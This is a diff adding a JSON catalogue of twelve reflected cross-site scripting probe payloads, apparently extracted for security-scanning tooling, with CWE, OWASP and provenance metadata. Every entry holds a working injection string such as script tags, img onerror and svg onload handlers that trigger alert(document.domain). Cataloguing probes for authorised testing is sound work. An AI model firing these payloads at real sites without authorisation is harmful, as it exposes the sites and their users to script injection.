@@ -1,0 +1,298 @@
+{
+  "category": "xss",
+  "entries": [
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<script>alert(document.domain)</script>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-10",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "\\'-alert(document.domain)//",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-11",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<ScRiPt>alert(document.domain)</sCrIpT>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-12",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-2",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<img src=x onerror=alert(document.domain)>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-3",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<svg/onload=alert(document.domain)>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-4",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<body onload=alert(document.domain)>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-5",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<input onfocus=alert(document.domain) autofocus>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-6",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<marquee onstart=alert(document.domain)>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-7",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "<details open ontoggle=alert(document.domain)>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-8",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "\"><img src=x onerror=alert(document.domain)>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    },
+    {
+      "category": "xss",
+      "confidence": "tentative",
+      "cwe": 79,
+      "id": "xss-reflected-9",
+      "indicators": [],
+      "kind": "query",
+      "mode": "probe",
+      "owasp": "A03:2021",
+      "payload": "'-alert(document.domain)-'",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xss-vulnerabilities-with-burpsuite",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XSS_WORDLIST"
+        }
+      ],
+      "severity": "medium",
+      "tags": [],
+      "technique": "reflected"
+    }
+  ],
+  "generators": [
+    "extract_skills@54a79883",
+    "extract_vault@621072a"
+  ],
+  "schema_version": 1
+}
